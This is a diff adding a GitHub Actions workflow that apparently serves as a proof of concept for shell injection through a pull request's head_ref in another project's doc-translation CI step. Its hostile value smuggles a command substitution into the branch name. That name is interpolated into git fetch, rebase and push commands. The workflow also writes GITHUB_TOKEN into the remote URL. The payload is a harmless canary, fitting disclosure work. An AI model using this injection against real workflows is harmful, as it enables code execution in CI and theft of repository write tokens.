@@ -1,0 +1,58 @@
+name: HEADREF-INJECTION-POC
+# Faithful reduction of pinterest/starrocks .github/workflows/ci-doc-translater.yml
+# "Commit and Push" step. The only difference is that pr_data is emitted locally
+# instead of fetched from the PR API. All three interpolations of
+# ${{ steps.pr_data.outputs.head_ref }} are copied verbatim.
+on:
+  workflow_dispatch:
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+      pull-requests: write
+    steps:
+      - name: Checkout PR (simulated attacker fork branch)
+        uses: actions/checkout@v4
+        with:
+          path: pr_code
+          fetch-depth: 0
+
+      - name: Get PR Information (simulated)
+        id: pr_data
+        run: |
+          # Target: echo "head_ref=$(echo $PR_JSON | jq -r '.head.ref')" >> $GITHUB_OUTPUT
+          # A PR head_ref is fully attacker-chosen for a fork PR.
+          echo 'head_ref=canary$(echo${IFS}HEADREF-INJECTION-EXECUTED>/tmp/headref_canary.txt)' >> "$GITHUB_OUTPUT"
+          echo 'head_repo_name=ahmed7xxx/worm-ai-cicd-poc' >> "$GITHUB_OUTPUT"
+          echo 'base_sha=027463a6c59be95d28b995ba7a9916623d68c629' >> "$GITHUB_OUTPUT"
+
+      - name: Commit and Push
+        run: |
+          cd pr_code
+          git config --global user.name "github-actions[bot]"
+          git config --global user.email "github-actions[bot]@users.noreply.github.com"
+          mkdir -p docs/ja
+          echo '# canary translation' > docs/ja/injected-translation.md
+          if [[ -n $(git status --porcelain docs/) ]]; then
+            git add docs/
+            git commit -m "docs: automated translation via Gemini [skip ci]"
+
+            git remote set-url origin https://x-access-token:${{ secrets.GITHUB_TOKEN }}@github.com/${{ steps.pr_data.outputs.head_repo_name }}.git
+
+            git fetch origin ${{ steps.pr_data.outputs.head_ref }}
+            git rebase origin/${{ steps.pr_data.outputs.head_ref }}
+
+            git push origin HEAD:refs/heads/${{ steps.pr_data.outputs.head_ref }}
+          else
+            echo "No translation changes to commit."
+          fi
+
+      - name: Canary readout (always)
+        if: always()
+        run: |
+          echo "--- canary file ---"
+          cat /tmp/headref_canary.txt 2>/dev/null || echo "NOT EXECUTED"
+          echo "--- PAT persisted in .git/config by set-url ---"
+          sed 's#https://x-access-token:[^@]*@#https://x-access-token:[REDACTED]@#' pr_code/.git/config | grep -n 'url = ' || true
